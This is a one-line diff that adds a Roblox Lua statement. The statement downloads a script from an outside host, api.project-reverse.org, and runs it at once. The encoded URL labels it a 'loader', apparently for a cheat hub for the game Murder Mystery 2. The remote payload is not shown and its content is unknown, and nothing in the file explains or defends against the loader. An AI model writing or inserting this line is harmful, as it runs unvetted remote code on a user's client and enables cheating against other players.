@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6ImVhNzFjYzY4LTdlOGQtNGQ4YS04OTdjLTJkMjA5YWYxMGVmMSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJtbTJuZXd1aSJ9fQ"))()
